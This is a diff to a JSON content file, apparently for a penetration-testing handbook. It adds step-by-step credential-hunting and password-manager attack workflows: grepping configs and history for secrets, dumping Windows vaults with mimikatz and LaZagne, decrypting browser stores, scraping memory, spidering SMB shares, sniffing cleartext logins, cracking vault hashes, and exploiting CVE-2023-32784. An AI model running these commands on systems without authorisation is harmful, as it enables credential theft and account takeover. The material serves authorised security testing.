@@ -35668,6 +35668,860 @@
    "commandCount": 6
   },
   {
+   "slug": "credential-hunting",
+   "title": "Credential Hunting — Windows, Linux, Shares & Captures",
+   "navTitle": "",
+   "icon": "🔎",
+   "sector": "tradecraft",
+   "group": "tradecraft",
+   "groupLabel": "Credentials & Pivoting",
+   "kind": "workflow",
+   "order": 40,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "credhunt"
+   ],
+   "description": "after a shell, the fastest path inward is usually a password somebody left behind: a script with `-p`, a deployment answer file, a browser vault, a share full of configs. Credential hunting is a filesystem and memory review, not a cracker. Work from the cheapest artefacts (history, configs) to the expensive ones (process memory), and keep every hit tied to the file and line it came from.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "credential-hunting-windows-artefacts",
+     "title": "Windows artefacts",
+     "rawTitle": "Windows artefacts",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "credential-hunting-01",
+       "n": "01",
+       "title": "Read history, scripts and notes",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bat",
+         "code": "type \"%APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\"\nfindstr /SIM /C:\"password\" *.txt *.ini *.cfg *.config *.xml *.ps1 *.yml\nfindstr /S /I /C:\"passw\" C:\\Users\\*\\.git\\config C:\\Users\\*\\Desktop\\*.txt 2>nul\ndir /s /b *.kdbx *.ovpn *.rdp *.rdg 2>nul"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "commands that typed a password (`net user`, `mysql -p`, `sshpass`), connection strings, and the path of a vault or remote-access profile. PowerShell history is plain text and survives reboots.",
+        "decision": "a credential appears → test it against the service it names, once, and record the source. Only paths → open the file (Step 02) or move to the application vaults (Step 03).",
+        "next": "Step 02 or Step 03.",
+        "mistake": "grepping only the current directory. `findstr /S` recurses, and users keep notes on the Desktop and in `Documents`.",
+        "evidence": "the file path, the line that contains the secret (redacted in the report), and the service it belongs to."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "credential-hunting-02",
+       "n": "02",
+       "title": "Decode deployment and application configs",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bat",
+         "code": "type C:\\Windows\\Panther\\Unattend.xml\ntype C:\\Windows\\System32\\Sysprep\\unattend.xml\nfindstr /S /I /C:\"Password\" C:\\Windows\\Panther\\*.xml C:\\Windows\\System32\\Sysprep\\*.xml\ntype C:\\inetpub\\wwwroot\\web.config"
+        },
+        {
+         "lang": "bash",
+         "code": "# back on Kali, decode what the file stores\necho -n \"<BASE64_BLOB>\" | base64 -d; echo"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an `AdministratorPassword` or `AutoLogon` block in an unattend file, a clear-text or base64 `Value`, and connection strings in `web.config`. Base64 is encoding, not encryption.",
+        "decision": "the value decodes to a password → try it against the local admin or the named service. The file only names an account → add it to the user list and move on.",
+        "next": "Step 03 for stored application credentials.",
+        "mistake": "treating the base64 string as a hash and sending it to a cracker. Decode it first.",
+        "evidence": "the config path, the element or setting, the decoded value, and the account it belongs to."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "credential-hunting-03",
+       "n": "03",
+       "title": "Dump application and Windows vaults",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bat",
+         "code": "cmdkey /list\nrunas /savecred /user:<USERNAME> cmd.exe\nmimikatz.exe \"privilege::debug\" \"vault::list\" \"vault::cred /patch\" exit\nSharpDPAPI.exe credentials\nLaZagne.exe all"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "local administrator for the memory paths; `cmdkey` needs only the current user. LaZagne, Mimikatz and SharpDPAPI are separate binaries.",
+        "lookFor": "a `Domain:interactive=` target in `cmdkey /list`, a decrypted vault entry, or LaZagne sections for browsers, `WinSCP`, `FileZilla`, `PuTTY` and `OpenVPN`.",
+        "decision": "`runas /savecred` works → you have that user's token with no password. The vault decrypts → record the credential and its scope. Nothing stored → stop here and hunt the filesystem instead.",
+        "next": "reuse the credential on the matching service, or Step 04 if the host is Linux.",
+        "mistake": "running `runas /savecred` and expecting a new window in a non-interactive shell. It needs a desktop session; otherwise extract the vault directly.",
+        "evidence": "the `cmdkey` target list, the tool and module used, and the recovered account."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-linux-artefacts",
+     "title": "Linux artefacts",
+     "rawTitle": "Linux artefacts",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "credential-hunting-04",
+       "n": "04",
+       "title": "Search configs, cron and shell history",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "for l in .conf .config .cnf .env; do echo \"== $l\"; find / -name \"*$l\" 2>/dev/null | grep -vE \"/(usr|lib|share|doc)/\"; done\ngrep -rIl -E \"password|passwd|secret|api_key\" /var/www /opt /srv /home 2>/dev/null | head -30\ncat /etc/crontab; ls -la /etc/cron.*/ 2>/dev/null\ngrep -hE \"mysql|sshpass|curl -u|net use\" /home/*/.bash_history 2>/dev/null | tail -30\nsudo grep -hE \"Accepted|session opened|COMMAND=\" /var/log/auth.log* 2>/dev/null | tail -30"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`.env` and `wp-config.php` with database credentials, backup scripts that run as root with an embedded password, and history lines that show the exact command a user ran.",
+        "decision": "a service credential appears → try it against that service. A script runs as root from a world-writable directory → note it for privilege escalation as well.",
+        "next": "Step 05 for browser and memory stores.",
+        "mistake": "reading `/etc/shadow` first. It is usually unreadable, and the plaintext in configs and history is worth more.",
+        "evidence": "the file and line, the service, and the account the secret belongs to."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "credential-hunting-05",
+       "n": "05",
+       "title": "Browser vaults and process memory",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "python3 firefox_decrypt.py ~/.mozilla/firefox/*.default-release/\npython3 laZagne.py browsers\nsudo python3 mimipenguin.py\nstrings /proc/1/environ 2>/dev/null | grep -iE \"pass|token|secret\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the user's home directory readable; `sudo` for memory scraping. `mimipenguin`, `laZagne` and `firefox_decrypt` are not installed by default — fetch them, or use the manual path below.",
+        "lookFor": "cleartext logins from `firefox_decrypt`, a LaZagne browser section, or a password or token in a process environment. `mimipenguin` reads `sshd`, `gdm`, `lightdm` and `vsftpd` memory when it has root.",
+        "decision": "logins decrypt → test them against the sites and any internal service with the same account. Nothing decrypts → the master password is required; that is the password-manager page.",
+        "next": "Step 06 for shares, or reuse the credential directly.",
+        "mistake": "assuming a locked browser profile is empty. The `key4.db` and `logins.json` files are readable without the browser running.",
+        "evidence": "the profile path, the tool or file read, and the accounts recovered."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-shared-and-captured-credentials",
+     "title": "Shared and captured credentials",
+     "rawTitle": "Shared and captured credentials",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "credential-hunting-06",
+       "n": "06",
+       "title": "Spider shares for configs and scripts",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' --shares\nnxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' --spider <SHARE_NAME> --content --pattern \"passw\"\nsmbclient \"//<TARGET_IP>/<SHARE_NAME>\" -U \"<DOMAIN>/<USERNAME>%<PASSWORD>\" -c 'recurse ON; prompt OFF; mget *'\ndocker run --rm -v \"$PWD/manspider:/root/.manspider\" blacklanternsecurity/manspider <TARGET_IP> -c 'passw' -u '<USERNAME>' -p '<PASSWORD>'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "valid domain credentials and at least read access to one share. `manspider` and `Snaffler` are optional; `nxc` and `smbclient` are enough to start.",
+        "lookFor": "`.config`, `.ps1`, `.bat`, `.ini`, `.kdbx` and `.ovpn` files, deployment scripts with embedded service accounts, and IT shares that hold more than they should.",
+        "decision": "a file contains a credential → pull just that file, record the share and path, and test the account. A share is huge → filter by extension and name before copying.",
+        "next": "reuse the credential, or return to Step 01 with the new account.",
+        "mistake": "mirroring an entire share. It is slow, noisy, and puts far more client data on your disk than the engagement needs.",
+        "evidence": "the share, the file path, the matching line, and the account."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "credential-hunting-07",
+       "n": "07",
+       "title": "Mine captures for cleartext protocols",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "tshark -r <FILE> -Y 'http.request.method == \"POST\"' -T fields -e ip.src -e ip.dst -e http.file_data\ntshark -r <FILE> -Y 'ftp.request.command == \"USER\" || ftp.request.command == \"PASS\"' -T fields -e ip.src -e ftp.request.arg\ntshark -r <FILE> -Y 'http.authorization' -T fields -e ip.src -e http.authorization\ntshark -r <FILE> -Y 'snmp' -T fields -e ip.src -e snmp.community | sort -u\nsudo tcpdump -i <INTERFACE> -A -s 0 'tcp port 80' | grep -Ei 'user|pass|login'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a PCAP you are authorised to hold, or a capture interface in scope. Only cleartext protocols yield anything: HTTP, FTP, Telnet, SNMP v1/v2, and some mail.",
+        "lookFor": "form fields with `user`/`pass`, FTP `USER`/`PASS` pairs, Basic auth headers, and SNMP community strings that double as passwords.",
+        "decision": "a credential appears → decode Basic auth (`base64 -d`) and test it. Only TLS traffic → the capture is useless without the key; stop.",
+        "next": "reuse the credential, or report the cleartext protocol as a finding in its own right.",
+        "mistake": "capturing for hours before filtering. Start with a display filter so you read credentials, not packets.",
+        "evidence": "the capture file, the frame or stream, the decoded credential, and the protocol."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "credhunt",
+       "tags": [
+        "credhunt"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Password in shell history",
+         "Test once against the named service (Step 01/04)",
+         "Spray it everywhere"
+        ],
+        [
+         "Unattend or `.env` secret",
+         "Decode and verify (Step 02/04)",
+         "Treat base64 as a hash"
+        ],
+        [
+         "`cmdkey` target present",
+         "`runas /savecred` or vault dump (Step 03)",
+         "Ask the user for the password"
+        ],
+        [
+         "Browser `logins.json` readable",
+         "Decrypt the profile (Step 05)",
+         "Assume it needs the master password"
+        ],
+        [
+         "Share full of configs",
+         "Pull matching files only (Step 06)",
+         "Mirror the share"
+        ],
+        [
+         "PCAP has only TLS",
+         "Report the encryption, stop (Step 07)",
+         "Try to break TLS"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`findstr` finds nothing",
+         "Wrong working directory",
+         "Use `/S` with an absolute path"
+        ],
+        [
+         "Base64 will not decode",
+         "It is not base64, or has newlines",
+         "`tr -d '\\n'` first, check the padding"
+        ],
+        [
+         "`runas /savecred` opens nothing",
+         "No interactive session",
+         "Extract the vault instead"
+        ],
+        [
+         "`mimipenguin` finds nothing",
+         "Not root, or no cached credential",
+         "Re-run with `sudo`, check the process list"
+        ],
+        [
+         "`firefox_decrypt` errors",
+         "Profile in use or wrong path",
+         "Copy the profile and run offline"
+        ],
+        [
+         "`nxc --spider` slow",
+         "Deep share, many files",
+         "Narrow with `--pattern` and one share"
+        ],
+        [
+         "`tshark` shows no fields",
+         "TLS or wrong protocol filter",
+         "Confirm the protocol is cleartext"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "Each artefact path and the line or setting that held the secret.",
+        "The decoding or extraction tool and its output.",
+        "The account, the service it was tested against, and the result.",
+        "Share or capture source, with the file/frame reference.",
+        "Every secret stored according to the engagement rules, never in the report body."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`findstr /?`, `cmdkey /?`, `runas /?`.",
+        "LaZagne:",
+        "Mimikatz:",
+        "SharpDPAPI:",
+        "mimipenguin:",
+        "firefox_decrypt:",
+        "Snaffler:",
+        "manspider:",
+        "`tshark(1)`, `tcpdump(8)`."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "credential-hunting-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `findstr`-equivalent tooling (`grep`), `base64`, `nxc`, `smbclient`, `tshark` and `tcpdump`. Windows-only binaries (`cmdkey`, `runas`, Mimikatz, SharpDPAPI, LaZagne) and optional tools (`mimipenguin`, `firefox_decrypt`, `Snaffler`, `manspider`) are named with their source and were not executed here. No target was contacted, so every step is **Documented**. Paths, vault formats and share layouts are environment dependent; Steps 03, 05, 06 and 07 are **Advanced** because they read another user's secrets or capture traffic."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 8
+  },
+  {
+   "slug": "password-managers",
+   "title": "Password Managers — Vaults, Browsers & Memory",
+   "navTitle": "",
+   "icon": "🗝️",
+   "sector": "tradecraft",
+   "group": "tradecraft",
+   "groupLabel": "Credentials & Pivoting",
+   "kind": "workflow",
+   "order": 50,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "vaults"
+   ],
+   "description": "a password manager is the highest-value file on a workstation: one master password opens every other credential the user owns. The product decides the attack. KeePass leaves a `.kdbx` file you can copy and crack offline, browser stores decrypt with the logged-on user's key, and a running KeePass can leak its master password from memory. Identify the product before you pick the method.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "password-managers-locate-and-identify",
+     "title": "Locate and identify",
+     "rawTitle": "Locate and identify",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "password-managers-01",
+       "n": "01",
+       "title": "Find the vault files",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "find / -iname \"*.kdbx\" -o -iname \"*.kdb\" 2>/dev/null\nfind /home /root \\( -path \"*/.config/*\" -o -path \"*/.local/share/*\" \\) \\( -iname \"*1password*\" -o -iname \"*bitwarden*\" \\) 2>/dev/null\nls -la ~/.mozilla/firefox/*/logins.json ~/.config/google-chrome/*/Login\\ Data 2>/dev/null"
+        },
+        {
+         "lang": "bat",
+         "code": "dir /s /b *.kdbx *.kdb 2>nul\ndir /s /b \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Login Data\" 2>nul\ndir /s /b \"%APPDATA%\\1Password\" \"%APPDATA%\\Bitwarden\" 2>nul"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `.kdbx` on a share, Desktop or backup folder; browser `Login Data` and `logins.json`; and product folders under `%APPDATA%`/`.config`. A vault in a synced folder is worth more than one on a single workstation.",
+        "decision": "a KeePass file exists → Step 02 then Step 03. Only browser stores → Step 03 (browser path). Nothing local → check shares and backups, then stop.",
+        "next": "Step 02.",
+        "mistake": "searching only the current user's home. Vaults live on shares, in `Documents`, and in old profile backups.",
+        "evidence": "the vault path, its owner, size and modification time."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "password-managers-02",
+       "n": "02",
+       "title": "Identify the product and format",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "file <FILE>\nxxd -l 16 <FILE>\nsqlite3 <DATABASE> \".tables\" 2>/dev/null\nkeepass2john <FILE> | head -c 60; echo"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`KDBX` magic bytes and a KeePass version, a SQLite database with `logins`/`Login Data` tables, or a product-specific JSON store. The hash prefix confirms the format before you spend time cracking.",
+        "decision": "KeePass `.kdbx` → Step 03. SQLite browser store → Step 03 (browser). Encrypted JSON with a product header → use that product's `2john` helper or its own decrypt path.",
+        "next": "Step 03.",
+        "mistake": "assuming every `.kdbx` is the same version. KeePass 1.x and 2.x use different formats and different hashcat modes.",
+        "evidence": "the magic bytes or version string, the table list, and the tool used to read it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-extract-and-crack",
+     "title": "Extract and crack",
+     "rawTitle": "Extract and crack",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "password-managers-03",
+       "n": "03",
+       "title": "Extract the right verifier",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "keepass2john <FILE> > <HASH_FILE>\nbitwarden2john <FILE> > <HASH_FILE>\n1password2john <FILE> > <HASH_FILE>\nhead -c 80 <HASH_FILE>; echo"
+        },
+        {
+         "lang": "bash",
+         "code": "# browser stores are decrypted, not cracked: copy the profile first\ncp -a ~/.mozilla/firefox/*.default-release /tmp/profile\npython3 firefox_decrypt.py /tmp/profile"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `$keepass$`, `$bitwarden$` or 1Password prefix. Browser `Login Data` has no hash to crack; it needs the OS keyring, DPAPI or the profile's `key4.db`.",
+        "decision": "a hash line is produced → Step 04. Browser-only → decrypt with LaZagne or `firefox_decrypt` and skip to Step 06.",
+        "next": "Step 04 or Step 06.",
+        "mistake": "pointing `hashcat` at the `.kdbx` file itself. It needs the extracted hash, not the database.",
+        "evidence": "the helper, the hash prefix, and the original file's SHA-256."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "password-managers-04",
+       "n": "04",
+       "title": "Crack the master password",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "john --wordlist=<WORDLIST> --rules <HASH_FILE>\nhashcat -m 13400 <HASH_FILE> <WORDLIST> --force\nhashcat -m 13400 <HASH_FILE> --show\nhashcat --example-hashes | grep -iE \"keepass|bitwarden|1password\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`Status: Cracked`, the plaintext in the potfile, and a mode number that matches the prefix. KeePass 2.x is mode 13400; confirm the others in `--example-hashes` rather than guessing.",
+        "decision": "cracked → Step 06. A long run with no result → add rules and a mask built from the target's naming conventions, and check whether an older backup of the vault exists with a weaker password.",
+        "next": "Step 06.",
+        "mistake": "running a huge mask on a KDBX hash. KeePass uses many KDF rounds; a targeted wordlist with rules beats brute force.",
+        "evidence": "the mode, wordlist and rules, the runtime, and the recovered secret (stored per the engagement rules)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "password-managers-05",
+       "n": "05",
+       "title": "Recover the master password from memory",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo procdump -ma KeePass.exe /tmp/keepass.dmp 2>/dev/null || sudo dotnet-dump collect -p \"$(pgrep -f KeePass)\" -o /tmp/keepass.dmp\nstrings /tmp/keepass.dmp | grep -iE \"master|keepass\" | head -20\npython3 keepass-password-dumper.py /tmp/keepass.dmp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a running KeePass 2.x process and the ability to dump it. CVE-2023-32784 affects versions before 2.54; patched builds do not leak. The dump is large and sensitive.",
+        "lookFor": "a sequence of characters from the master password in the dump, with the first character missing — the known limitation of the bug. Recover the rest by cracking or by trying candidates.",
+        "decision": "a near-complete password appears → guess the first character and open the vault (Step 06). Nothing usable → fall back to Step 04.",
+        "next": "Step 06.",
+        "mistake": "dumping the wrong process or a patched KeePass and concluding the technique is dead. Check the KeePass version first.",
+        "evidence": "the KeePass version, the dump command, and the recovered fragment."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-use-and-finish",
+     "title": "Use and finish",
+     "rawTitle": "Use and finish",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "password-managers-06",
+       "n": "06",
+       "title": "Open the vault and prove reuse",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "keepassxc-cli open <FILE>\nkeepassxc-cli show -s <FILE> <KEYWORD>\npython3 laZagne.py all"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "entries for domain admin accounts, SSH keys, service accounts and cloud consoles. A master password that is also the user's domain password collapses two findings into one.",
+        "decision": "the vault opens → record the categories of secrets it holds and test one account on one service. The password is reused on the domain → treat it as a domain credential and follow the AD pages.",
+        "next": "reuse the credential, then Step 07.",
+        "mistake": "exporting and testing every entry at once. It locks accounts, floods logs, and turns a clean finding into an incident.",
+        "evidence": "the vault path, the entry names (not the secrets), and the one successful reuse."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "password-managers-07",
+       "n": "07",
+       "title": "Clean up and report",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "rm -f /tmp/profile /tmp/keepass.dmp <HASH_FILE>\nshred -u <FILE>.copy 2>/dev/null || true\nls -la /tmp | grep -iE \"kdbx|dump|profile\" || true"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "copied profiles, dumps and hash files removed, and only the evidence you are required to keep.",
+        "decision": "the report needs proof → quote the vault path, product, version and cracking method, not the plaintext. Legal hold → keep the original hash and the file, not a decrypted export.",
+        "next": "reporting.",
+        "mistake": "leaving a decrypted export or a memory dump in `/tmp`. Both contain every credential the user owned.",
+        "evidence": "the cleanup commands, the retained artefact hashes, and a statement of what was not retained."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "vaults",
+       "tags": [
+        "vaults"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "`.kdbx` file",
+         "`keepass2john` → mode 13400 (Steps 03/04)",
+         "Point hashcat at the database"
+        ],
+        [
+         "Browser `Login Data`",
+         "Decrypt with the user context (Step 03/06)",
+         "Treat it as a hash"
+        ],
+        [
+         "KeePass running, version below 2.54",
+         "Memory dump (Step 05)",
+         "Assume the vault is uncrackable"
+        ],
+        [
+         "Bitwarden or 1Password store",
+         "Product helper, then confirm the mode (Steps 03/04)",
+         "Guess the mode number"
+        ],
+        [
+         "Master password reused as domain password",
+         "Treat as a domain credential (Step 06)",
+         "Test every entry"
+        ],
+        [
+         "Vault is old and has backups",
+         "Try the older copy (Step 04)",
+         "Spend days on the current file"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`keepass2john` prints nothing",
+         "KDBX 1.x or corrupt file",
+         "Check the magic bytes, use the matching helper"
+        ],
+        [
+         "`No hashes loaded`",
+         "Wrong hashcat mode",
+         "Match the prefix in `--example-hashes`"
+        ],
+        [
+         "Crack is extremely slow",
+         "KDF rounds",
+         "Rules and a targeted list, not a mask"
+        ],
+        [
+         "`firefox_decrypt` fails",
+         "Profile locked or wrong path",
+         "Copy the profile and run offline"
+        ],
+        [
+         "Memory dump has no password",
+         "KeePass 2.54+, or wrong process",
+         "Check the version, dump the right PID"
+        ],
+        [
+         "Vault opens but entries are stale",
+         "Old backup file",
+         "Look for a newer `.kdbx` before reporting"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "Vault path, product and version, with the file's SHA-256.",
+        "The helper used and the hash prefix.",
+        "The cracking mode, wordlist and rules, and the runtime.",
+        "Memory extraction: version, dump command and recovered fragment.",
+        "The entry categories found, and the one account whose reuse was proven."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "KeePass:",
+        "KeePassXC CLI:",
+        "`keepass2john`, `bitwarden2john`, `1password2john` from John the Ripper.",
+        "CVE-2023-32784:",
+        "keepass-password-dumper:",
+        "Hashcat example hashes:",
+        "LaZagne:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "password-managers-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `john`, `hashcat`, `keepass2john`, `bitwarden2john`, `1password2john`, `sqlite3` and `strings`. `mimipenguin`, `firefox_decrypt`, `keepass-password-dumper`, `procdump` and `dotnet-dump` are optional or Windows-side tools and were not executed here, so their steps name the binary and its source. No vault was cracked, so every step is **Documented**. KDF rounds, product versions and hash modes are environment dependent; Steps 04–06 are **Advanced** because they consume significant compute or read another user's secrets. General file-cracking mechanics are on the protected-files page; this page is the product-specific path."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 9
+  },
+  {
    "id": "tool-reference",
    "slug": "tool-reference",
    "title": "Tool Reference — Executables, Packages & Verification Status",
@@ -35723,7 +36577,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "385"
+         "399"
         ]
        ]
       },
@@ -35991,7 +36845,7 @@
          "Kali / Linux",
          "root (or CAP_NET_RAW)",
          "Use -w to capture and read it back with -r; filtering on the interface you actually route through (tun0) avoids empty captures.",
-         "Troubleshooting"
+         "Troubleshooting, Credential Hunting"
         ],
         [
          "**telnet**",
@@ -36066,7 +36920,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
+         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
         ],
